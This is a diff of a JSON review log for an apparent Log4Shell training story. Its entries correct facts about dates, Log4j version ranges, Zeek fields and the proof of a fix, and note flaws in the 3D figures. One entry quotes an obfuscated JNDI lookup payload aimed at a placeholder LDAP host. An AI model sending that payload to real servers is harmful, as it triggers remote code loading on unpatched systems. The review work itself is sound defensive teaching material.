+      "expected": "13 December 2021 is the date of the blog post, not of rule 1005. The archived page of that day has only the rules 1000 and 1001 (https://web.archive.org/web/20211213082932/https://coreruleset.org/20211213/crs-and-log4j-log4shell-cve-2021-44228/). The author announced rule 1005 on 15 December 2021: 'I've update the blog post ... with a new generic rule 1005' (https://api.github.com/repos/coreruleset/coreruleset/issues/2331/comments, 2021-12-15T08:17:32Z). Write 'on 15 December 2021' or 'in December 2021'. The wording 'in December 2021' in the mitigation of log4j-evt-2 and in the source list is correct.",
+      "state": "FIXED",
+      "foundInRound": 4,
+      "foundBy": "fact-reviewer-b01-r4",
+      "cause": "content",
+      "repair": "The text now says December 2021. The first page of 13 December held rules 1000 and 1001 only; rule 1005 was added on 15 December.",
+      "closedInRound": 5
+    },
+    {
+      "id": "D-053",
+      "check": "C2",
+      "severity": "S3",
+      "section": "step-2",
+      "observed": "Still open from D-042: log4j-evt-3 is dated 28 December 2021 (ts 1640685300) and is labelled 'format of Zeek 6.2 and later'. The step text says 'Zeek (version 6.2 or later)', and the machine list presents this Zeek as the sensor of the story. Nothing says that this version is newer than the story.",
+      "expected": "Zeek 6.2.0 was published on 2024-02-20 (https://api.github.com/repos/zeek/zeek/releases/tags/v6.2.0), so no sensor of December 2021 could write this format. Add a short note, for example that the sample shows how a current Zeek would record this traffic.",
+      "state": "FIXED",
+      "foundInRound": 4,
+      "foundBy": "fact-reviewer-b01-r4",
+      "cause": "process",
+      "repair": "Same cause as D-042: the helper no longer replaces the event text, and the step text says that Zeek 6.2 is newer than the story.",
+      "closedInRound": 5
+    },
+    {
+      "id": "D-054",
+      "check": "C5",
+      "severity": "S3",
+      "section": "step-1",
+      "observed": "Picture text of step 1, phase 2: 'Request 2 nests lookups around single letters, so the literal text never appears.' The mapping says 'Request 2 with nested lookups'.",
+      "expected": "Request 2 is ${${lower:j}ndi:ldap://198.51.100.42:1389/a} everywhere in the file. It hides exactly one letter in one inner lookup, and the step text says 'The second request writes one letter in a roundabout way'. Write 'Request 2 nests one lookup around the letter j' and 'with a nested lookup'.",
+      "state": "FIXED",
+      "foundInRound": 4,
+      "foundBy": "fact-reviewer-b01-r4",
+      "cause": "content",
+      "repair": "The text now says one lookup around the letter j, and the mapping says a nested lookup.",
+      "closedInRound": 5
+    },
+    {
+      "id": "D-055",
+      "check": "D4",
+      "severity": "S3",
+      "section": "briefing",
+      "observed": "scene1-3-director and all pictures of scene1-strip-phase3: all walls, inside and outside, stop at one straight horizontal line near the top of the picture. Above it is only an empty pale strip.",
+      "expected": "The walls continue to the picture edge, or there is a recognisable ceiling or sky.",
+      "state": "FIXED",
+      "foundInRound": 4,
+      "foundBy": "blind-reviewer-b01-r4b",
+      "cause": "scene",
+      "repair": "The walls of the overview are 3.7 m high and go past the upper edge of every camera view.",
+      "closedInRound": 5
+    },
+    {
+      "id": "D-056",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-2",
+      "observed": "scene3-8-view_c and scene3-4-director, also scene1-3-director: the red person's raised arm ends at the elbow in a flat, squared-off wedge that sticks out sideways, so the upper arm and forearm look pressed together.",
+      "expected": "A rounded elbow with a clear upper arm and forearm, held closer to the body.",
+      "state": "OPEN",
+      "foundInRound": 4,
+      "foundBy": "blind-reviewer-b01-r4b",
+      "cause": "model-kit",
+      "repair": "Upper arm and forearm each have a rigid end piece at the elbow, so a strongly bent sleeve keeps its thickness and forms a real corner."
+    },
+    {
+      "id": "D-057",
+      "check": "D4",
+      "severity": "S3",
+      "section": "briefing",
+      "observed": "scene1-2-director, scene1-6-view_a and scene2-8-view_c: from behind, the clerk's hair ends very high on the head and leaves a large bare area above the neck, so the hair looks like a cap.",
+      "expected": "The hair reaches down to the nape.",
+      "state": "FIXED",
+      "foundInRound": 4,
+      "foundBy": "blind-reviewer-b01-r4b",
+      "cause": "model-kit",
+      "repair": "The hair goes down to the nape.",
+      "closedInRound": 6
+    },
+    {
+      "id": "D-058",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-2",
+      "observed": "scene3-4-director, scene3-5-director and scene3-8-view_c, also scene1-7-view_b: the clerk holds the handset at the front of the cheek, with the fingers next to the eye, instead of clearly at the ear.",
+      "expected": "The earpiece sits on the ear, the mouthpiece is near the mouth, and the fingers are around the handle.",
+      "state": "OPEN",
+      "foundInRound": 4,
+      "foundBy": "blind-reviewer-b01-r4b",
+      "cause": "motion-kit",
+      "repair": "The handset follows the ear, the microphone points to the mouth, and the elbow hangs down beside the body."
+    },
+    {
+      "id": "D-059",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-2",
+      "observed": "scene3-3-director compared with scene3-4-director, also scene1-6-view_a compared with scene1-7-view_b: the clerk's hair bun is visible when the head is bent and disappears completely when the face is seen from the front, so it briefly looks like a different person.",
+      "expected": "The bun or another clear feature stays visible from the front.",
+      "state": "FIXED",
+      "foundInRound": 4,
+      "foundBy": "blind-reviewer-b01-r4b",
+      "cause": "model-kit",
+      "repair": "The bun sits on top of the head and is visible from every side.",
+      "closedInRound": 5
+    },
+    {
+      "id": "D-060",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-4",
+      "observed": "scene5-4-director and scene5-7-view_b, also scene1-8-view_c: small skin-coloured speckles at the ends of the sleeves, as if the wrist comes through the cloth.",
+      "expected": "A clean sleeve edge around the wrist.",
+      "state": "FIXED",
+      "foundInRound": 4,
+      "foundBy": "blind-reviewer-b01-r4b",
+      "cause": "model-kit",
+      "repair": "The wrist inside the sleeve is thinner than the cloth.",
+      "closedInRound": 6
+    },
+    {
+      "id": "D-061",
+      "check": "D4",
+      "severity": "S3",
+      "section": "briefing",
+      "observed": "scene1-strip-phase4, pictures 4 to 6: the clerk crosses the short distance to the door with very wide, lunging steps.",
+      "expected": "Normal walking steps for a small room.",
+      "state": "FIXED",
+      "foundInRound": 4,
+      "foundBy": "blind-reviewer-b01-r4b",
+      "cause": "motion-kit",
+      "repair": "Steps are at most 0.52 m for a person of normal height, and their number follows from the way.",
+      "closedInRound": 6
+    },
+    {
+      "id": "D-062",
+      "check": "C1",
+      "severity": "S2",
+      "section": "step-4",
+      "observed": "Explanation of log4j-evt-7: 'This line is the proof that the repair works: the text appears unchanged in the log, and conn.log shows no new connection of 10.20.40.22 to the outside.' The same proof is given in keySpecs PROOF of step 4 and in board tooltip l44-proof ('Send the test header again. The text must appear unchanged in the log, and no connection may follow.').",
+      "expected": "The unchanged text does not prove that the library was repaired. Log4j 2.14.1 also writes the header unchanged when the lookup fails, and here FW-EGRESS-01 already makes it fail. By the source at rel/2.14.1: JndiLookup.lookup() catches the NamingException and returns null; MapLookup, the default lookup, returns null for an unknown key; StrSubstitutor calls buf.replace() only if varValue != null, and it resolves ${lower:j} in a separate buffer (bufName). So ${${lower:j}ndi:ldap://...} stays in the message character by character (https://raw.githubusercontent.com/apache/logging-log4j2/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/StrSubstitutor.java and .../lookup/JndiLookup.java). This follows from reading the code; it was not run. A missing outbound connection can also be the effect of the firewall. Say that the text alone is not enough, and add the evidence that separates the two cases: the new process causes no new EGRESS-DENY entry on FW-EGRESS-01 (the old process did, log4j-evt-6), and the installed version is 2.17.1.",
+      "state": "FIXED",
+      "foundInRound": 5,
+      "foundBy": "fact-reviewer-b01-r5",
+      "cause": "content",
+      "repair": "The proof now asks for the version check of the library as well. An unchanged log line alone is no longer called a proof.",
+      "closedInRound": 6
+    },
+    {
+      "id": "D-063",
+      "check": "C1",
+      "severity": "S2",
+      "section": "step-2",
+      "observed": "'All versions from 2.0-beta9 to 2.14.1 behave like this without any special setting, except the later repair releases 2.3.1 and 2.12.2.' Board tooltip l44-r14 says the same: 'All versions from 2.0-beta9 to 2.14.1 evaluate expressions in logged messages by default, except the repair releases 2.3.1 and 2.12.2.'",
+      "expected": "The list of exceptions is not complete, and it contradicts step 4, which recommends 2.12.4 for Java 7 and 2.3.2 for Java 6. Both numbers lie between 2.0-beta9 and 2.14.1, so by this sentence they would be vulnerable. Apache gives the affected ranges as [2.0-beta9, 2.3.1), [2.4, 2.12.2) and [2.13.0, 2.15.0) (https://logging.apache.org/security.html). NVD also excludes 2.12.3. MessagePatternConverter at rel/2.12.4 and rel/2.3.2 has no lookup in messages. Write for example 'except the repair releases for old Java versions (2.3.1 and later 2.3.x, 2.12.2 and later 2.12.x)'.",
+      "state": "FIXED",
+      "foundInRound": 5,
+      "foundBy": "fact-reviewer-b01-r5",
+      "cause": "content",
+      "repair": "The list of repaired releases is complete: 2.3.1 and later for Java 6, 2.12.2 and later for Java 7.",
+      "closedInRound": 6
+    },
+    {
+      "id": "D-064",
+      "check": "C2",
+      "severity": "S3",
+      "section": "step-3",
+      "observed": "rawLog of log4j-evt-4 (Zeek http.log) ends with \"user_agent\":\"Java/1.8.0_181\",\"status_code\":200,\"response_body_len\":1274.",
+      "expected": "Zeek defines the http.log fields in the order user_agent, origin, request_body_len, response_body_len, status_code (record Info in https://raw.githubusercontent.com/zeek/zeek/v7.0.0/scripts/base/protocols/http/main.zeek). A shortened line may leave fields out, but it does not change their order. Write \"response_body_len\":1274,\"status_code\":200.",
+      "state": "FIXED",
+      "foundInRound": 5,
+      "foundBy": "fact-reviewer-b01-r5",
+      "cause": "content",
+      "repair": "The fields of the shortened http.log line stand in the order of Zeek.",
+      "closedInRound": 6
+    },
+    {
+      "id": "D-065",
+      "check": "D4",
+      "severity": "S2",
+      "section": "step-2",
+      "observed": "scene3-6-view_a and scene3-2-director: when the clerk looks down to the side, the brow and lashes on the left of the picture stand outside the outline of the face, like loose strokes in the air.",
+      "expected": "Brows and lashes stay on the face or are hidden when the head turns.",
+      "state": "FIXED",
+      "foundInRound": 5,
+      "foundBy": "blind-reviewer-b01-r5",
+      "cause": "model-kit",
+      "repair": "Brows and lashes are placed at the depth of the skin and turn with the curve of the face.",
+      "closedInRound": 6
+    },
+    {
+      "id": "D-066",
+      "check": "D4",
+      "severity": "S2",
+      "section": "memory-forensics",
+      "observed": "scene6-7-view_b and scene6-3-director: the far brow of the man in white sticks out past the edge of his face while he looks down at the magnifying glass.",
+      "expected": "The far brow follows the curve of the head and does not leave the outline.",
+      "state": "FIXED",
+      "foundInRound": 5,
+      "foundBy": "blind-reviewer-b01-r5",
+      "cause": "model-kit",
+      "repair": "Brows and lashes are placed at the depth of the skin and turn with the curve of the face.",
+      "closedInRound": 6
+    },
+    {
+      "id": "D-067",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-2",
+      "observed": "scene3-4-director, scene3-5-director and scene3-8-view_c (also scene1-7-view_b): a finger of the hand holding the handset lies across the cheek and seems to poke the corner of the mouth. The hand does not clearly close around the handset.",
+      "expected": "Fingers wrap around the handset grip and stay clear of the mouth.",
+      "state": "OPEN",
+      "foundInRound": 5,
+      "foundBy": "blind-reviewer-b01-r5",
+      "cause": "motion-kit",
+      "repair": "The hand holds the lower half of the handset, and the fingers point to the back, clear of the cheek."
+    },
+    {
+      "id": "D-068",
+      "check": "D4",
+      "severity": "S3",
+      "section": "briefing",
+      "observed": "scene1-1-director: the near arm of the red person seems to end in a rounded stump at the elbow. The forearm is hidden, and only a small dark piece of glove shows at the paper.",
+      "expected": "Forearm and hand are visible enough to show who holds the paper.",
+      "state": "FIXED",
+      "foundInRound": 5,
+      "foundBy": "blind-reviewer-b01-r5",
+      "cause": "scene",
+      "repair": "The stranger stands beside the middle of the window, so upper arm, forearm and hand with the note are visible.",
+      "closedInRound": 6
+    },
+    {
+      "id": "D-069",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-3",
+      "observed": "scene4-7-view_b and scene4-3-director: the clerk's rear foot looks twisted while she walks away from the door. The shoe points back and outward and there is a lump at the ankle.",
+      "expected": "The rear foot points roughly in the walking direction, with the heel lifting and the toe on the floor.",
+      "state": "FIXED",
+      "foundInRound": 5,
+      "foundBy": "blind-reviewer-b01-r5",
+      "cause": "motion-kit",
+      "repair": "A foot stays planted only while its toe points roughly forward. The new check B9 finds the fault in every scene.",
+      "closedInRound": 6
+    },
+    {
+      "id": "D-070",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-2",
+      "observed": "scene3-6-view_a, also scene1-6-view_a and scene2-8-view_c: the edge of the dark vest is ragged at the shoulders and looks like spilled paint on the blue shirt.",
+      "expected": "A clean vest edge at shoulder and armhole.",
+      "state": "FIXED",
+      "foundInRound": 5,
+      "foundBy": "blind-reviewer-b01-r5",
+      "cause": "model-kit",
+      "repair": "The vest is cut with rounded seams on a finer grid and moves with the bones of the top below it.",
+      "closedInRound": 6
+    },
+    {
+      "id": "D-071",
+      "check": "D4",
+      "severity": "S3",
+      "section": "memory-forensics",
+      "observed": "scene6-8-view_c and scene6-4-director: while he holds the green lid, the upper arm behind the raised forearm shows as a separate rounded lump, so the shoulder and arm do not read as one limb.",
+      "expected": "A continuous line from shoulder to elbow to hand.",
+      "state": "OPEN",
+      "foundInRound": 5,
+      "foundBy": "blind-reviewer-b01-r5",
+      "cause": "motion-kit",
+      "repair": "The person stands further from the lid, on the side of the hinge, so the arm is one readable line."
+    },
+    {
+      "id": "D-072",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-2",
+      "observed": "scene3-4-director and scene3-8-view_c: the phone cord runs into the top of the phone just behind the keys, with no visible socket.",
+      "expected": "The cord enters at the side or back of the phone body.",
+      "state": "FIXED",
+      "foundInRound": 5,
+      "foundBy": "blind-reviewer-b01-r5",
+      "cause": "model-kit",
+      "repair": "The telephone has a socket at its side, and the coiled cord is visible at all times, in an open loop when the handset is down.",
+      "closedInRound": 6
+    },
+    {
+      "id": "D-073",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-3",
+      "observed": "scene4-1-director to scene4-5-director: the wall camera throws a shadow much longer than its body, and its mount is hidden from the front, so the camera seems to float before the wall.",
+      "expected": "A visible bracket and a shadow that clearly belongs to it.",
+      "state": "FIXED",
+      "foundInRound": 5,
+      "foundBy": "blind-reviewer-b01-r5",
+      "cause": "scene",
+      "repair": "The camera has a visible foot and arm on the wall, and light along the walls gives it a short shadow.",
+      "closedInRound": 6
+    },
+    {
+      "id": "D-074",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-3",
+      "observed": "scene4-6-view_a and scene1-3-director: the back of the van is a fully open shell with no rear doors or shutter to be seen.",
+      "expected": "Open rear doors or a raised shutter.",
+      "state": "FIXED",
+      "foundInRound": 5,
+      "foundBy": "blind-reviewer-b01-r5",
+      "cause": "model-kit",
+      "repair": "The van has two rear doors with windows, hinges and handles, which stand open.",
+      "closedInRound": 6
+    },
+    {
+      "id": "D-075",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-4",
+      "observed": "scene5-7-view_b: a small dark gap with a ragged edge shows at the technician's right armpit, where the sleeve meets the green vest.",
+      "expected": "The sleeve and vest meet in a closed, clean seam.",
+      "surface": "3d",
+      "state": "OPEN",
+      "foundInRound": 6,
+      "foundBy": "blind-reviewer-b01-r6"
+    },
+    {
+      "id": "D-076",
+      "check": "D4",
+      "severity": "S3",
+      "section": "memory-forensics",
+      "observed": "scene6-7-view_b: small grey gaps show at both armpits of the white coat when the examiner leans forward.",
+      "expected": "The coat stays closed at the armholes when the arms move forward.",
+      "surface": "3d",
+      "state": "OPEN",
+      "foundInRound": 6,
+      "foundBy": "blind-reviewer-b01-r6"
+    },
+    {
+      "id": "D-077",
+      "check": "D4",
+      "severity": "S3",
+      "section": "step-3",
+      "observed": "scene4-3-director: the near hand holds the red box only near its rear lower edge, while most of the box reaches forward without visible support.",
+      "expected": "The hands sit under the middle of the box or hold both sides, so that its weight is carried.",
+      "surface": "3d",
+      "state": "OPEN",
+      "foundInRound": 6,
+      "foundBy": "blind-reviewer-b01-r6"
+    },
+    {
+      "id": "D-078",
+      "check": "C5",
+      "severity": "S2",
+      "section": "step-1",
+      "observed": "The diagram sentence of step 1 says that the link from the attacker to EDGE-GW-02 is \"monitored by Node ⑥ (#6 Zeek and auditd)\". (Found in the planted spot check. The two planted errors are left out here.)",
+      "expected": "Another part of the file contradicts this. Node 6 is described as \"Zeek at the outbound link, auditd on APP-JVM-01\" and \"Records what the server does, not what the header looks like\". The only evidence that the file gives for step 1 is the Nginx access log. The sentence should name that log.",
+      "state": "OPEN",
+      "foundInRound": 6,
+      "foundBy": "fact-reviewer-b01-s1"
+    }
+  ],
+  "design": 2,
+  "designs": [
+    "Story and rooms stay, because the blind reviewer explained them and chose the right attack. New are the mechanics that failed: hands under the load, a hand that turns with a lid, feet that follow every turn in small steps, a trunk that turns with a crossing arm, loads that go up before they go sideways, and sets without a visible edge."
+  ]
+}
